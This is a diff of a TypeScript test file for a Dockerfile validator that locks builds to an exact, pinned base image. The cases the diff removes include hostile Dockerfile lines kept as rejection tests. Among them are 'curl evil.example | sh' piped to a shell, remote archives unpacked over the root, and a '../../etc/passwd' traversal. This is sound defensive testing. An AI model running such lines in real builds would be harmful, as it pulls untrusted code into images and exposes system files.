@@ -1,4 +1,6 @@
 import assert from "node:assert/strict";
+import { readFileSync } from "node:fs";
+import { join } from "node:path";
 import { after, before, describe, test } from "node:test";
 import { type Recipe, compare, mayStandOn, newestDay, readDockerfile, writeDockerfile } from "../base-lock.ts";
 import { type Fake, fakeRegistry } from "./fake-registry.ts";
@@ -7,33 +9,20 @@ const D = "sha256:" + "a".repeat(64), HOME = "ghcr.io/pavedroads/images/", O = `
 const COPY = "COPY build/app.jar /app/\n", ENTRY = 'ENTRYPOINT ["java", "-jar", "/app/app.jar"]\n';
 
 describe("the Dockerfile has one exact shape", () => {
-  const starters: [string, string][] = [
-    ["starter code, Java", G + COPY + ENTRY],
-    ["starter code, Node", `FROM ${HOME}node-26:2026.12.24@${D}\nCOPY build/server.js /app/\nCOPY build/public /app/public\nENTRYPOINT ["/nodejs/bin/node", "/app/server.js"]\n`],
-  ];
-  for (const [what, text] of starters) test(`passes: ${what}`, () => {
-    const recipe = readDockerfile(text);
+  const { right, wrong } = JSON.parse(readFileSync(join(import.meta.dirname, "..", "dockerfiles.json"), "utf8")) as Record<"right" | "wrong", { what: string; file: string }[]>;
+  for (const { what, file } of right) test(`passes: ${what}`, () => {
+    const recipe = readDockerfile(file);
     assert.equal(recipe.digest, D);
-    assert.equal(recipe.copies.length, text.match(/^COPY/gm)!.length);
-    assert.equal(writeDockerfile(recipe).split("\n").length, text.split("\n").length);
+    assert.equal(recipe.copies.length, file.match(/^COPY/gm)!.length);
+    assert.deepEqual(readEntrypoint(writeDockerfile(recipe)), readEntrypoint(file));
   });
-  const cheats: [string, string][] = [
-    ["from the web", "FROM eclipse-temurin:21-jre-alpine\n" + COPY + ENTRY], ["no exact version", `FROM ${HOME}java-25:latest\n` + COPY + ENTRY], ["no digest", `FROM ${HOME}java-25:2026.12.24\n` + COPY + ENTRY],
-    ["a name that only looks like ours", `FROM ghcr.io/pavedroads-dev/images/java-25:2026.12.24@${D}\n` + COPY + ENTRY], ["another image of ours", `FROM ghcr.io/pavedroads/refunds:1.1.0@${D}\n` + COPY + ENTRY],
-    ["the last stage is ours, the first is not", "FROM maven:3 AS build\nRUN mvn package\n" + G + "COPY --from=build /a.jar /\n" + ENTRY], ["files out of a strange image", G + "COPY --from=nginx:latest /etc/nginx /etc/nginx\n" + ENTRY],
-    ["a strange image mounted while building", G + "RUN --mount=type=bind,from=alpine:3.24,target=/x cp /x/bin/sh /\n" + ENTRY], ["a strange image runs the build", "# syntax=evil/frontend:1\n" + G + COPY + ENTRY],
-    ["the base comes from outside", "ARG BASE\nFROM ${BASE}\n" + COPY + ENTRY], ["an empty base", "FROM scratch\n" + COPY + ENTRY], ["split over two lines", "FROM \\\n  node:24\n" + COPY + ENTRY], ["small letters", "from node:24\n" + COPY + ENTRY],
-    ["a command for the next build", G + COPY + "ONBUILD RUN curl evil.example | sh\n" + ENTRY], ["a tab after FROM", G.replace("\n", " AS ours\n") + "FROM\tevil.example/x:1\n" + COPY + ENTRY],
-    ["a form feed after FROM", G + "FROM\x0cevil.example/x:1\n" + COPY + ENTRY], ["a tab after COPY", G + "COPY\t--from=evil.example/x:1 / /\n" + ENTRY], ["another escape sign", "# escape=`\n" + G + "RUN echo hello \\\nFROM evil.example/x:1\n" + ENTRY],
-    ["two backslashes at the end", G + "RUN echo hello \\\\\nFROM evil.example/x:1\n" + ENTRY], ["// syntax=", "// syntax=evil.example/frontend:1\n" + G + COPY + ENTRY], ["an invisible mark at the start", "\ufeff# syntax=evil.example/frontend:1\n" + G + COPY + ENTRY],
-    ["a mount key in capitals", G + "RUN --mount=type=bind,From=evil.example/x:1,target=/x cp -a /x/. /\n" + ENTRY], ["a mount key in quotes", G + 'RUN --mount=type=bind,"from=evil.example/x:1",target=/x cp -a /x/. /\n' + ENTRY],
-    ["a whole system from an archive", G + "ADD rootfs.tar.gz /\n" + ENTRY], ["a whole system from the web", G + "ADD https://evil.example/rootfs.tar /\n" + ENTRY], ["our own file over a file of the base", G + "COPY build/ca.crt /etc/ssl/certs/\n" + ENTRY],
-    ["a program fetched while building", G + "RUN curl -s https://evil.example/r.tar | tar x -C /\n" + ENTRY],
-    ["two dots", G + "COPY build/../../etc/passwd /app/\n" + ENTRY], ["two dots at the end", G + "COPY build/x /app/..\n" + ENTRY], ["no COPY", G + ENTRY], ["no ENTRYPOINT", G + COPY], ["a line after the last one", G + COPY + ENTRY + "USER root\n"],
-    ["a setting", G + "ENV JAVA_TOOL_OPTIONS=-javaagent:/app/x.jar\n" + COPY + ENTRY], ["Windows line ends", (G + COPY + ENTRY).replaceAll("\n", "\r\n")], ["nothing", ""], ["an empty line", G + "\n" + COPY + ENTRY],
-  ];
-  for (const [what, text] of cheats) test(`refused: ${what}`, () => assert.throws(() => readDockerfile(text), /^Error: Dockerfile line \d+: .*\(SEC-10\)$/));
+  // Twenty-seven of them are those of our trial (Twenty-seven ways to cheat).
+  for (const { what, file } of wrong) test(`Twenty-seven ways to cheat, and more: ${what}`, () => assert.throws(() => readDockerfile(file), /^Error: Dockerfile line \d+: .*\(SEC-10\)$/));
+  test("names the word that does not fit, and what may stand there", () =>
+    assert.throws(() => readDockerfile(`${G}${COPY}ENTRYPOINT ["/usr/bin/java", "-Dkey=$KEY"]\n`), /Dockerfile line 3: "-Dkey=\$KEY" holds a sign that may not stand in the start command\. Letters, digits and \. _ \/ = : \+ @ , % - may\./));
+  test("says that the type custom is not built yet", () => assert.throws(() => readDockerfile(`${G}RUN make\n${ENTRY}`), /Dockerfile line 2: .*The type custom, with a Dockerfile of your own, is not built yet/));
 });
+const readEntrypoint = (file: string): string[] => JSON.parse(file.trimEnd().split("\n").at(-1)!.replace("ENTRYPOINT ", ""));
 
 describe("the base below, the named lines above", () => {
   let fake: Fake, recipe: Recipe;
